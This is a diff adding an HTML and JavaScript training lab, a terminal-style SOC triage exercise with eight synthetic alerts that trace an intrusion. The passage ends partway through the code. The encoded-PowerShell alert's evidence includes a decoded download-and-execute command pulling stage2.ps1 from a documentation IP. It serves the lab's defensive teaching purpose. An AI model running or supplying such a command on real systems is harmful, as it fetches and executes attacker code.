@@ -1,0 +1,1278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SOC Triage Terminal — L1 Investigation Lab</title>
+<style>
+  :root{
+    --bg:#FEF5ED;
+    --surface:#FFFFFF;
+    --soft:#D3E4CD;
+    --border:#ADC2A9;
+    --muted:#99A799;
+    --text:#1F2A1F;
+    --sub:#4A5A4A;
+    --accent:#3D90D7;
+    --accent-dark:#2A6FA8;
+    --accent-soft:#E8F1FA;
+    --ok:#166534;
+    --ok-bg:#DCFCE7;
+    --warn:#92400E;
+    --warn-bg:#FEF3C7;
+    --crit:#991B1B;
+    --crit-bg:#FEE2E2;
+    --na:#5B21B6;
+    --na-bg:#EDE9FE;
+    --radius:10px;
+    --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;
+    --sans:system-ui,-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  }
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    background:var(--bg);color:var(--text);
+    font-family:var(--sans);font-size:14.5px;line-height:1.55;
+    -webkit-font-smoothing:antialiased;
+  }
+  .wrap{max-width:1280px;margin:0 auto;padding:0 20px}
+
+  header.top{background:var(--surface);border-bottom:1px solid var(--border);padding:22px 0 18px}
+  h1{font-size:23px;margin:0 0 4px;letter-spacing:-.01em}
+  .subtitle{color:var(--sub);font-size:13.5px;margin:0;max-width:820px}
+  .stats-row{display:flex;flex-wrap:wrap;gap:8px;margin-top:14px}
+  .stat{
+    display:inline-flex;align-items:center;gap:6px;
+    background:var(--accent-soft);color:var(--accent-dark);
+    border:1px solid #BBD7EE;border-radius:999px;
+    padding:4px 11px;font-size:12px;font-weight:600;
+  }
+  .stat.stat-tp{background:var(--ok-bg);color:var(--ok);border-color:#86EFAC}
+  .stat.stat-fp{background:var(--na-bg);color:var(--na);border-color:var(--na-bd)}
+  .stat.stat-escalated{background:var(--crit-bg);color:var(--crit);border-color:#FCA5A5}
+  .stat.stat-unreviewed{background:#F3F6F1;color:var(--sub);border-color:var(--border)}
+
+  main{padding:20px 0 40px}
+
+  .terminal{
+    background:var(--surface);border:1px solid var(--border);
+    border-radius:var(--radius);overflow:hidden;
+    box-shadow:0 1px 3px rgba(0,0,0,.03);
+  }
+  .terminal-chrome{
+    display:flex;align-items:center;gap:8px;
+    background:var(--soft);border-bottom:1px solid var(--border);
+    padding:8px 14px;
+  }
+  .chrome-dot{
+    width:11px;height:11px;border-radius:50%;
+    background:var(--border);
+  }
+  .chrome-dot.red{background:#E88C8C}
+  .chrome-dot.yellow{background:#E8C58C}
+  .chrome-dot.green{background:#8CE8A1}
+  .chrome-title{
+    margin-left:8px;font-size:12px;font-weight:600;color:var(--sub);
+    font-family:var(--mono);
+  }
+
+  .terminal-body{
+    display:flex;flex-direction:column;
+    height:640px;
+    max-height:calc(100vh - 280px);
+  }
+  .terminal-output{
+    flex:1 1 auto;overflow-x:auto;overflow-y:auto;
+    padding:16px 18px;
+    font-family:var(--mono);font-size:12.5px;line-height:1.55;
+    color:var(--text);background:var(--surface);
+  }
+  .out-line{white-space:pre;min-height:1.55em}
+  .out-line.blank{min-height:.5em}
+
+  .terminal-input-line{
+    display:flex;align-items:center;gap:8px;
+    border-top:1px solid var(--border);
+    padding:11px 18px;
+    background:var(--surface);
+  }
+  .prompt{
+    font-family:var(--mono);font-size:12.5px;font-weight:700;
+    color:var(--accent);white-space:nowrap;flex:0 0 auto;
+  }
+  .terminal-input{
+    flex:1 1 auto;border:none;outline:none;background:transparent;
+    font-family:var(--mono);font-size:12.5px;color:var(--text);
+    padding:0;
+  }
+  .terminal-input::placeholder{color:var(--muted);opacity:.6}
+
+  .footer-hint{
+    margin-top:12px;color:var(--muted);font-size:12.5px;
+    display:flex;flex-wrap:wrap;gap:14px;align-items:center;
+  }
+  .footer-hint .chip{
+    display:inline-block;font-family:var(--mono);font-size:11.5px;
+    color:var(--accent-dark);background:var(--accent-soft);
+    border:1px solid #BBD7EE;border-radius:4px;
+    padding:1px 7px;
+  }
+
+  /* --- text styles used in terminal output --- */
+  .dim{color:var(--muted)}
+  .sub{color:var(--sub)}
+  .accent{color:var(--accent-dark);font-weight:600}
+  .ok{color:var(--ok);font-weight:600}
+  .warn{color:var(--warn);font-weight:600}
+  .crit{color:var(--crit);font-weight:600}
+  .prompt-echo{color:var(--accent);font-weight:700}
+
+  .sev-p1{color:#FFFFFF;background:var(--crit);padding:1px 6px;border-radius:4px;font-weight:700;font-size:11px}
+  .sev-p2{color:var(--crit);background:var(--crit-bg);padding:1px 6px;border-radius:4px;font-weight:700;font-size:11px}
+  .sev-p3{color:var(--warn);background:var(--warn-bg);padding:1px 6px;border-radius:4px;font-weight:700;font-size:11px}
+  .sev-p4{color:var(--accent-dark);background:var(--accent-soft);padding:1px 6px;border-radius:4px;font-weight:700;font-size:11px}
+
+  .status-unreviewed{color:var(--muted)}
+  .status-tp{color:var(--ok);font-weight:700}
+  .status-fp{color:var(--na);font-weight:700}
+  .status-escalated{color:var(--crit);font-weight:700}
+
+  /* --- cards for reference below terminal --- */
+  .card{
+    background:var(--surface);border:1px solid var(--border);
+    border-radius:var(--radius);padding:18px 20px;margin-bottom:16px;
+  }
+  .card h2{font-size:16px;margin:0 0 8px}
+  .card p{margin:0 0 10px;color:var(--sub);font-size:13.5px}
+  .card table{width:100%;border-collapse:collapse;font-size:12.5px}
+  .card thead th{
+    background:var(--soft);color:var(--text);text-align:left;
+    padding:8px 10px;font-size:11.5px;text-transform:uppercase;
+    letter-spacing:.04em;border-bottom:1px solid var(--border);
+  }
+  .card tbody td{padding:8px 10px;border-bottom:1px solid #E6EEE3;vertical-align:top;color:var(--sub)}
+  .card tbody tr:last-child td{border-bottom:none}
+  .card code{
+    font-family:var(--mono);font-size:12px;
+    background:#F0F4EE;padding:1px 5px;border-radius:4px;color:#3A4A3A;
+  }
+
+  footer.bottom{
+    border-top:1px solid var(--border);padding:18px 0;
+    color:var(--muted);font-size:12.5px;margin-top:20px;
+  }
+
+  @media(max-width:900px){
+    .terminal-body{height:520px;max-height:none}
+    .terminal-output{font-size:11.5px}
+  }
+</style>
+</head>
+<body>
+
+<header class="top">
+  <div class="wrap">
+    <h1>SOC Triage Terminal</h1>
+    <p class="subtitle">
+      An L1 investigation workbench. Eight realistic SOC alerts start as
+      <em>Unreviewed</em> — inspect them, enrich them, assign a verdict, and
+      export the incident report. Every verdict is your own; nothing is
+      pre-filled.
+    </p>
+    <div class="stats-row" id="statsRow"></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+  <div class="terminal" id="terminal-window">
+    <div class="terminal-chrome">
+      <span class="chrome-dot red"></span>
+      <span class="chrome-dot yellow"></span>
+      <span class="chrome-dot green"></span>
+      <span class="chrome-title">soc@triage — lab-synthetic-v1</span>
+    </div>
+    <div class="terminal-body">
+      <div class="terminal-output" id="terminal-output"></div>
+      <div class="terminal-input-line">
+        <span class="prompt">soc@triage:~$</span>
+        <input type="text" class="terminal-input" id="terminal-input"
+               autocomplete="off" autocorrect="off" autocapitalize="off"
+               spellcheck="false" placeholder="type a command, or 'help'">
+      </div>
+    </div>
+  </div>
+
+  <div class="footer-hint">
+    <span>Try:</span>
+    <span class="chip">alerts</span>
+    <span class="chip">inspect ALT-2026-0412-001</span>
+    <span class="chip">help</span>
+    <span style="margin-left:auto">↑/↓ history · Tab completes commands · Ctrl+L clears</span>
+  </div>
+
+  <div class="card" style="margin-top:20px">
+    <h2>Command reference</h2>
+    <table>
+      <thead>
+        <tr><th style="width:32%">Command</th><th>What it does</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><code>alerts</code></td><td>List all alerts in the queue. Optional filter: <code>unreviewed</code>, <code>reviewed</code>, <code>escalated</code>, <code>tp</code>, <code>fp</code>.</td></tr>
+        <tr><td><code>inspect &lt;id&gt;</code></td><td>Full alert detail: metadata, MITRE mapping, affected asset, raw evidence, related alerts, current verdict.</td></tr>
+        <tr><td><code>whois &lt;ip&gt;</code></td><td>IP enrichment: ASN, organisation, country, abuse contact, rDNS, first/last seen, and which alerts reference it.</td></tr>
+        <tr><td><code>headers &lt;id&gt;</code></td><td>HTTP request and response headers for alerts that carry HTTP evidence, plus the observed indicators.</td></tr>
+        <tr><td><code>verdict &lt;id&gt; tp|fp|escalate "&lt;rationale&gt;"</code></td><td>Record a disposition. A rationale is required; it becomes the justification in the report.</td></tr>
+        <tr><td><code>note &lt;id&gt; &lt;text&gt;</code></td><td>Add a free-text investigation note. Timestamped and included in the exported report.</td></tr>
+        <tr><td><code>status</code></td><td>Show the current triage counts.</td></tr>
+        <tr><td><code>report</code></td><td>Preview the Markdown incident report in the terminal.</td></tr>
+        <tr><td><code>export [md|json]</code></td><td>Download the report. No argument downloads both files.</td></tr>
+        <tr><td><code>reset</code></td><td>Clear all verdicts and notes. Alerts return to Unreviewed. Asks for confirmation.</td></tr>
+        <tr><td><code>clear</code></td><td>Clear the terminal output. State is preserved.</td></tr>
+        <tr><td><code>help</code></td><td>List the commands again.</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="card">
+    <h2>What is in the lab</h2>
+    <p>
+      The dataset is a synthetic SOC queue — <strong>lab-synthetic-v1</strong> —
+      built for training. All IPs are from documentation ranges
+      (203.0.113.0/24, 198.51.100.0/24) and the internal 10.20.0.0/16 subnet.
+      Hosts, users, and change tickets are invented. No real client data is
+      present anywhere in this file or its exports.
+    </p>
+    <p>
+      The eight alerts form a coherent story (brute force → credential stuffing →
+      HTTP beacon → DNS tunnelling → lateral movement → encoded PowerShell → data
+      exfiltration) plus one benign after-hours admin sign-in that should be
+      verified against the change calendar. Verdicts are yours to assign — a
+      genuine L1 does not label an alert without reading the evidence first.
+    </p>
+  </div>
+
+</div>
+</main>
+
+<footer class="bottom">
+  <div class="wrap">
+    SOC Triage Terminal — single-file reference. No verdicts are pre-filled; every
+    disposition is recorded by the analyst after inspection.
+  </div>
+</footer>
+
+<script>
+(function () {
+  "use strict";
+
+  /* =====================================================================
+     DATASET — synthetic lab telemetry (documentation IP ranges)
+     ===================================================================== */
+
+  var DATASET_ID = "lab-synthetic-v1";
+  var DATASET_NOTE = "Synthetic lab telemetry. All IPs are from RFC 5737 documentation ranges and RFC 1918 private space. No real client data.";
+
+  var ALERTS = [
+    {
+      id: "ALT-2026-0412-001",
+      source: "SIEM",
+      rule_name: "Multiple Failed Logons",
+      time_detected_utc: "2026-04-12T09:14:22Z",
+      severity: "P3",
+      mitre: { technique: "T1110.001", name: "Password Guessing", tactic: "Credential Access" },
+      asset: { hostname: "FIN-WS-07", ip: "10.20.4.17", user: "jsmith", criticality: "Medium" },
+      description: "Twelve failed authentication attempts for user jsmith from external IP 203.0.113.45 within a 90-second window. No successful authentication from that source during the window.",
+      evidence: [
+        "2026-04-12T09:12:03Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:10Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:17Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:24Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:31Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:38Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:45Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:52Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:12:59Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:13:06Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:13:13Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3",
+        "2026-04-12T09:13:20Z src=203.0.113.45 user=jsmith event=4625 result=failure logon_type=3"
+      ],
+      evidence_note: "12 events total",
+      related_alerts: ["ALT-2026-0412-002"],
+      source_ip: "203.0.113.45"
+    },
+    {
+      id: "ALT-2026-0412-002",
+      source: "SIEM",
+      rule_name: "Successful Logon from Unusual Location",
+      time_detected_utc: "2026-04-12T09:48:03Z",
+      severity: "P2",
+      mitre: { technique: "T1078", name: "Valid Accounts", tactic: "Initial Access" },
+      asset: { hostname: "VPN-GW-01", ip: "10.20.0.1", user: "jsmith", criticality: "High" },
+      description: "Successful VPN authentication for jsmith from 203.0.113.45 (NL), 34 minutes after twelve failed attempts from the same source IP. First successful logon from that IP. Session did not require MFA.",
+      evidence: [
+        "2026-04-12T09:47:58Z src=203.0.113.45 user=jsmith event=4624 result=success logon_type=3 vpn_gateway=VPN-GW-01",
+        "2026-04-12T09:48:03Z src=203.0.113.45 user=jsmith event=4624 result=success session_id=S-1-5-21-8821-9934 mfa=no"
+      ],
+      evidence_note: "2 events total",
+      related_alerts: ["ALT-2026-0412-001", "ALT-2026-0412-003"],
+      source_ip: "203.0.113.45"
+    },
+    {
+      id: "ALT-2026-0412-003",
+      source: "EDR + Proxy",
+      rule_name: "Suspicious HTTP Beacon",
+      time_detected_utc: "2026-04-12T10:35:11Z",
+      severity: "P2",
+      mitre: { technique: "T1071.001", name: "Web Protocols", tactic: "Command and Control" },
+      asset: { hostname: "FIN-WS-07", ip: "10.20.4.17", user: "jsmith", criticality: "Medium" },
+      description: "47 HTTP POST requests from FIN-WS-07 to 203.0.113.45:443 with a consistent ~60-second interval, targeting /api/v2/beacon. Process: C:\\Users\\jsmith\\AppData\\Local\\Temp\\appsync.exe.",
+      evidence: [
+        "2026-04-12T09:50:11Z host=FIN-WS-07 process=appsync.exe dst=203.0.113.45:443 method=POST uri=/api/v2/beacon size=164",
+        "2026-04-12T09:51:12Z host=FIN-WS-07 process=appsync.exe dst=203.0.113.45:443 method=POST uri=/api/v2/beacon size=164",
+        "2026-04-12T09:52:13Z host=FIN-WS-07 process=appsync.exe dst=203.0.113.45:443 method=POST uri=/api/v2/beacon size=164",
+        "2026-04-12T09:53:14Z host=FIN-WS-07 process=appsync.exe dst=203.0.113.45:443 method=POST uri=/api/v2/beacon size=164",
+        "2026-04-12T09:54:15Z host=FIN-WS-07 process=appsync.exe dst=203.0.113.45:443 method=POST uri=/api/v2/beacon size=164"
+      ],
+      evidence_note: "47 events total, showing first 5",
+      related_alerts: ["ALT-2026-0412-002", "ALT-2026-0412-004", "ALT-2026-0412-007"],
+      source_ip: "203.0.113.45"
+    },
+    {
+      id: "ALT-2026-0412-004",
+      source: "DNS",
+      rule_name: "High-Entropy DNS Queries",
+      time_detected_utc: "2026-04-12T10:25:44Z",
+      severity: "P2",
+      mitre: { technique: "T1071.004", name: "DNS", tactic: "Command and Control" },
+      asset: { hostname: "FIN-WS-07", ip: "10.20.4.17", user: "jsmith", criticality: "Medium" },
+      description: "218 DNS queries from FIN-WS-07 to unique subdomains of cdn-sync.example with high-entropy labels (average 38 characters, hex/base32-like). Baseline for this host is 12 queries per hour to known internal domains.",
+      evidence: [
+        "2026-04-12T09:55:02Z host=FIN-WS-07 qname=a3f9b2c1d4e5f6g7h8i9j0k1l2m3n4o5.cdn-sync.example qtype=TXT",
+        "2026-04-12T09:55:19Z host=FIN-WS-07 qname=z1y2x3w4v5u6t7s8r9q0p1o2n3m4l5k6.cdn-sync.example qtype=TXT",
+        "2026-04-12T09:55:37Z host=FIN-WS-07 qname=b8c7d6e5f4g3h2i1j0k9l8m7n6o5p4q3.cdn-sync.example qtype=TXT",
+        "2026-04-12T09:55:54Z host=FIN-WS-07 qname=m1n2o3p4q5r6s7t8u9v0w1x2y3z4a5b6.cdn-sync.example qtype=TXT",
+        "2026-04-12T09:56:12Z host=FIN-WS-07 qname=q7r8s9t0u1v2w3x4y5z6a7b8c9d0e1f2.cdn-sync.example qtype=TXT"
+      ],
+      evidence_note: "218 events total, showing first 5",
+      related_alerts: ["ALT-2026-0412-003"],
+      source_ip: "10.20.4.17"
+    },
+    {
+      id: "ALT-2026-0412-005",
+      source: "EDR",
+      rule_name: "Suspicious SMB Lateral Movement",
+      time_detected_utc: "2026-04-12T10:20:33Z",
+      severity: "P2",
+      mitre: { technique: "T1021.002", name: "SMB/Windows Admin Shares", tactic: "Lateral Movement" },
+      asset: { hostname: "FIN-SRV-02", ip: "10.20.4.30", user: "jsmith", criticality: "High" },
+      description: "FIN-WS-07 opened SMB connections to FIN-SRV-02 admin shares (C$, ADMIN$). Service creation on FIN-SRV-02 was performed by jsmith, a Finance user with no IT role.",
+      evidence: [
+        "2026-04-12T10:15:11Z src=FIN-WS-07 dst=FIN-SRV-02:445 user=jsmith share=C$ access=write",
+        "2026-04-12T10:15:42Z src=FIN-WS-07 dst=FIN-SRV-02:445 user=jsmith action=service_create service_name=PSEXESVC",
+        "2026-04-12T10:16:03Z FIN-SRV-02 event=4697 service=PSEXESVC account=jsmith",
+        "2026-04-12T10:18:22Z FIN-SRV-02 event=4688 process=psexesvc.exe user=SYSTEM",
+        "2026-04-12T10:20:33Z FIN-SRV-02 event=1102 audit_log_cleared"
+      ],
+      evidence_note: "5 events total",
+      related_alerts: ["ALT-2026-0412-003"],
+      source_ip: "10.20.4.17"
+    },
+    {
+      id: "ALT-2026-0412-006",
+      source: "EDR",
+      rule_name: "Encoded PowerShell Execution",
+      time_detected_utc: "2026-04-12T10:16:44Z",
+      severity: "P3",
+      mitre: { technique: "T1059.001", name: "PowerShell", tactic: "Execution" },
+      asset: { hostname: "FIN-WS-07", ip: "10.20.4.17", user: "jsmith", criticality: "Medium" },
+      description: "powershell.exe executed with the -EncodedCommand flag from an unusual parent process. Command decoded to a network fetch routine pulling stage2 from the same C2 IP.",
+      evidence: [
+        "2026-04-12T10:16:41Z host=FIN-WS-07 parent=cmd.exe process=powershell.exe cmd=\"powershell -nop -w hidden -enc <base64>\"",
+        "2026-04-12T10:16:42Z host=FIN-WS-07 decoded_cmd=\"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage2.ps1')\"",
+        "2026-04-12T10:16:44Z host=FIN-WS-07 outbound_http dst=203.0.113.45 uri=/stage2.ps1 size=8241",
+        "2026-04-12T10:16:52Z host=FIN-WS-07 process=rundll32.exe parent=powershell.exe"
+      ],
+      evidence_note: "4 events total",
+      related_alerts: ["ALT-2026-0412-003"],
+      source_ip: "203.0.113.45"
+    },
+    {
+      id: "ALT-2026-0412-007",
+      source: "Proxy",
+      rule_name: "Large Outbound Transfer",
+      time_detected_utc: "2026-04-12T11:15:22Z",
+      severity: "P1",
+      mitre: { technique: "T1041", name: "Exfiltration Over C2 Channel", tactic: "Exfiltration" },
+      asset: { hostname: "FIN-WS-07", ip: "10.20.4.17", user: "jsmith", criticality: "Medium" },
+      description: "Approximately 250 MB transferred from FIN-WS-07 to 203.0.113.45 over 45 minutes. This is 15x the normal egress for this host. Destination matches the C2 IP from ALT-2026-0412-003.",
+      evidence: [
+        "2026-04-12T10:30:14Z host=FIN-WS-07 dst=203.0.113.45:443 bytes_out=2881442 duration=60s cumulative=2881442",
+        "2026-04-12T10:31:14Z host=FIN-WS-07 dst=203.0.113.45:443 bytes_out=2883410 duration=60s cumulative=5764852",
+        "2026-04-12T10:32:14Z host=FIN-WS-07 dst=203.0.113.45:443 bytes_out=2881922 duration=60s cumulative=8646774",
+        "2026-04-12T10:33:14Z host=FIN-WS-07 dst=203.0.113.45:443 bytes_out=2881044 duration=60s cumulative=11527818",
+        "2026-04-12T11:14:55Z host=FIN-WS-07 dst=203.0.113.45:443 bytes_out=2882250 duration=60s cumulative=258418822"
+      ],
+      evidence_note: "45 events total, showing first 4 and last",
+      related_alerts: ["ALT-2026-0412-003"],
+      source_ip: "203.0.113.45"
+    },
+    {
+      id: "ALT-2026-0412-008",
+      source: "SIEM",
+      rule_name: "After-Hours Admin Sign-In",
+      time_detected_utc: "2026-04-12T22:05:14Z",
+      severity: "P4",
+      mitre: { technique: "T1078", name: "Valid Accounts", tactic: "Initial Access" },
+      asset: { hostname: "FIN-SRV-02", ip: "10.20.4.30", user: "admin-svc", criticality: "High" },
+      description: "After-hours sign-in for admin-svc on FIN-SRV-02 from IT-ADMIN-05 (10.20.1.5). Off-hours admin access is a detection, not a finding. Cross-reference the change calendar before disposition.",
+      evidence: [
+        "2026-04-12T22:04:58Z src=10.20.1.5 user=admin-svc event=4624 result=success logon_type=3 host=FIN-SRV-02",
+        "2026-04-12T22:05:14Z change_ticket=CHG-2026-0412-014 approved_by=it-lead window=22:00-23:30 purpose=patch deployment",
+        "2026-04-12T22:05:30Z FIN-SRV-02 event=4688 process=msiexec.exe user=admin-svc args=/i patch-04-12.msi"
+      ],
+      evidence_note: "3 events total",
+      related_alerts: [],
+      source_ip: "10.20.1.5"
+    }
+  ];
+
+  var WHOIS = {
+    "203.0.113.45": {
+      asn: "AS64500",
+      org: "NordCloud Hosting BV",
+      country: "NL",
+      abuse: "abuse@nordcloud.example",
+      rdns: "vps-113-45.nordcloud.example",
+      first_seen: "2026-04-01",
+      last_seen: "2026-04-12",
+      type: "Hosting / VPS",
+      note: "Not associated with any known corporate network or partner."
+    },
+    "10.20.4.17": {
+      asn: "RFC1918",
+      org: "Internal — Finance subnet",
+      country: "Internal",
+      abuse: "abuse@corp.example",
+      rdns: "FIN-WS-07.corp.example",
+      first_seen: "2025-02-11",
+      last_seen: "2026-04-12",
+      type: "Internal workstation",
+      note: "Assigned to jsmith (Finance). Baseline egress is 12 queries/hour."
+    },
+    "10.20.4.30": {
+      asn: "RFC1918",
+      org: "Internal — Finance subnet",
+      country: "Internal",
+      abuse: "abuse@corp.example",
+      rdns: "FIN-SRV-02.corp.example",
+      first_seen: "2024-09-03",
+      last_seen: "2026-04-12",
+      type: "Internal server",
+      note: "Finance file server. SMB and RDP on the internal segment."
+    },
+    "10.20.0.1": {
+      asn: "RFC1918",
+      org: "Internal — Network perimeter",
+      country: "Internal",
+      abuse: "abuse@corp.example",
+      rdns: "VPN-GW-01.corp.example",
+      first_seen: "2024-01-15",
+      last_seen: "2026-04-12",
+      type: "VPN gateway",
+      note: "Corporate remote access gateway. MFA is enforced on most sessions but not all."
+    },
+    "10.20.1.5": {
+      asn: "RFC1918",
+      org: "Internal — IT admin subnet",
+      country: "Internal",
+      abuse: "abuse@corp.example",
+      rdns: "IT-ADMIN-05.corp.example",
+      first_seen: "2024-05-20",
+      last_seen: "2026-04-12",
+      type: "Internal admin workstation",
+      note: "Assigned to admin-svc (IT)."
+    }
+  };
+
+  var HTTP_LOGS = {
+    "ALT-2026-0412-003": {
+      method: "POST",
+      uri: "/api/v2/beacon",
+      host: "203.0.113.45",
+      request_headers: {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "Content-Type": "application/json",
+        "Content-Length": "164",
+        "Accept": "*/*",
+        "Connection": "keep-alive"
+      },
+      response_status: 200,
+      response_size: 512,
+      indicators: [
+        "47 requests in 45 minutes — consistent ~60s interval",
+        "URI /api/v2/beacon is not in the baseline for this host",
+        "Destination 203.0.113.45 is a hosting/VPS IP, not a known CDN or partner",
+        "User-Agent claims Chrome but the process is appsync.exe, not a browser",
+        "Destination matches the source IP of the auth alerts (ALT-001, ALT-002)"
+      ]
+    }
+  };
+
+  /* =====================================================================
+     STATE
+     ===================================================================== */
+
+  var STORAGE_KEY = "soc-triage-state-v1";
+
+  function loadState() {
+    try {
+      var raw = window.localStorage.getItem(STORAGE_KEY);
+      if (raw) {
+        var p = JSON.parse(raw);
+        if (p && typeof p === "object") {
+          return {
+            verdicts: p.verdicts || {},
+            notes: p.notes || {}
+          };
+        }
+      }
+    } catch (e) { /* start fresh */ }
+    return { verdicts: {}, notes: {} };
+  }
+
+  function saveState() {
+    try {
+      window.localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+    } catch (e) { /* ignore */ }
+  }
+
+  var state = loadState();
+
+  /* =====================================================================
+     UTILITIES
+     ===================================================================== */
+
+  function escapeHtml(s) {
+    if (s === null || s === undefined) return "";
+    return String(s)
+      .replace(/&/g, "&amp;")
+      .replace(/</g, "&lt;")
+      .replace(/>/g, "&gt;")
+      .replace(/"/g, "&quot;")
+      .replace(/'/g, "&#39;");
+  }
+
+  function padNbsp(s, n) {
+    return String(s).padEnd(n, "\u00A0");
+  }
+
+  function padHtml(text, n, cls) {
+    var padded = String(text).padEnd(n, "\u00A0");
+    if (cls) return '<span class="' + cls + '">' + padded + '</span>';
+    return padded;
+  }
+
+  function pad2(n) { return n < 10 ? "0" + n : "" + n; }
+
+  function nowUTC() {
+    var d = new Date();
+    return (
+      d.getUTCFullYear() + "-" + pad2(d.getUTCMonth() + 1) + "-" + pad2(d.getUTCDate()) +
+      "T" + pad2(d.getUTCHours()) + ":" + pad2(d.getUTCMinutes()) + ":" + pad2(d.getUTCSeconds()) + "Z"
+    );
+  }
+
+  function dateStamp() {
+    var d = new Date();
+    return (
+      d.getUTCFullYear() + "-" + pad2(d.getUTCMonth() + 1) + "-" + pad2(d.getUTCDate())
+    );
+  }
+
+  function findAlert(id) {
+    var target = String(id).toUpperCase();
+    for (var i = 0; i < ALERTS.length; i++) {
+      if (ALERTS[i].id.toUpperCase() === target) return ALERTS[i];
+    }
+    return null;
+  }
+
+  function tokenize(line) {
+    var tokens = [];
+    var current = "";
+    var inQuote = false;
+    var quoteChar = "";
+    for (var i = 0; i < line.length; i++) {
+      var ch = line[i];
+      if (inQuote) {
+        if (ch === quoteChar) {
+          inQuote = false;
+          quoteChar = "";
+        } else {
+          current += ch;
+        }
+      } else if (ch === '"' || ch === "'") {
+        inQuote = true;
+        quoteChar = ch;
+      } else if (ch === " " || ch === "\t") {
+        if (current) { tokens.push(current); current = ""; }
+      } else {
+        current += ch;
+      }
+    }
+    if (current) tokens.push(current);
+    return tokens;
+  }
+
+  function countVerdicts() {
+    var counts = { total: ALERTS.length, unreviewed: 0, tp: 0, fp: 0, escalated: 0 };
+    for (var i = 0; i < ALERTS.length; i++) {
+      var v = state.verdicts[ALERTS[i].id];
+      if (!v) counts.unreviewed++;
+      else if (v.verdict === "TP") counts.tp++;
+      else if (v.verdict === "FP") counts.fp++;
+      else if (v.verdict === "Escalated") counts.escalated++;
+    }
+    return counts;
+  }
+
+  /* =====================================================================
+     TERMINAL RENDER
+     ===================================================================== */
+
+  var outputEl = document.getElementById("terminal-output");
+  var inputEl = document.getElementById("terminal-input");
+  var statsRowEl = document.getElementById("statsRow");
+  var history = [];
+  var historyIndex = -1;
+
+  function println(html) {
+    var div = document.createElement("div");
+    div.className = "out-line";
+    div.innerHTML = html;
+    outputEl.appendChild(div);
+    outputEl.scrollTop = outputEl.scrollHeight;
+  }
+
+  function printBlank() {
+    var div = document.createElement("div");
+    div.className = "out-line blank";
+    div.innerHTML = "\u00A0";
+    outputEl.appendChild(div);
+  }
+
+  function updateStats() {
+    var c = countVerdicts();
+    statsRowEl.innerHTML =
+      '<span class="stat">' + c.total + ' alerts</span>' +
+      '<span class="stat stat-unreviewed">' + c.unreviewed + ' unreviewed</span>' +
+      '<span class="stat stat-tp">' + c.tp + ' TP</span>' +
+      '<span class="stat stat-fp">' + c.fp + ' FP</span>' +
+      '<span class="stat stat-escalated">' + c.escalated + ' escalated</span>';
+  }
+
+  function showBanner() {
+    println('<span class="accent">SOC Triage Terminal</span>  <span class="dim">—</span>  ' + DATASET_ID);
+    println('<span class="dim">' + ALERTS.length + ' alerts loaded. All statuses start as Unreviewed.</span>');
+    println('<span class="dim">Type "help" for commands, or "alerts" to view the queue.</span>');
+    printBlank();
+  }
+
+  /* =====================================================================
+     COMMANDS
+     ===================================================================== */
+
+  function cmdHelp() {
+    println('<span class="accent">Commands</span>');
+    println('  alerts [filter]                List alerts. Filter: unreviewed | reviewed | tp | fp | escalated');
+    println('  inspect &lt;id&gt;                   Show full alert detail');
+    println('  whois &lt;ip&gt;                     Enrich an IP from the lab lookup table');
+    println('  headers &lt;id&gt;                   Show HTTP evidence for an alert');
+    println('  verdict &lt;id&gt; tp|fp|escalate "reason"   Record a disposition');
+    println('  note &lt;id&gt; &lt;text&gt;                Add an investigation note');
+    println('  status                         Show current triage counts');
+    println('  report                         Preview the Markdown report in the terminal');
+    println('  export [md|json]               Download report (no arg = both)');
+    println('  reset                          Clear verdicts and notes');
+    println('  clear                          Clear the terminal output');
+    println('  help                           Show this list');
+  }
+
+  function cmdAlerts(args) {
+    var filter = args[0] ? args[0].toLowerCase() : "all";
+    var filtered = [];
+    for (var i = 0; i < ALERTS.length; i++) {
+      var a = ALERTS[i];
+      var v = state.verdicts[a.id];
+      var match = true;
+      if (filter === "unreviewed") match = !v;
+      else if (filter === "reviewed") match = !!v;
+      else if (filter === "tp") match = v && v.verdict === "TP";
+      else if (filter === "fp") match = v && v.verdict === "FP";
+      else if (filter === "escalated") match = v && v.verdict === "Escalated";
+      if (match) filtered.push(a);
+    }
+
+    var c = countVerdicts();
+    println(
+      '<span class="dim">' + c.total + ' alerts — ' +
+      c.unreviewed + ' unreviewed · ' +
+      c.tp + ' TP · ' +
+      c.fp + ' FP · ' +
+      c.escalated + ' escalated</span>'
+    );
+    printBlank();
+
+    if (filtered.length === 0) {
+      println('<span class="dim">No alerts match filter "' + escapeHtml(filter) + '".</span>');
+      return;
+    }
+
+    println(
+      '<span class="dim">' +
+      padNbsp("ID", 20) + "  " +
+      padNbsp("DETECTED (UTC)", 19) + "  " +
+      padNbsp("SEV", 3) + "  " +
+      padNbsp("STATUS", 12) + "  " +
+      "RULE" +
+      '</span>'
+    );
+
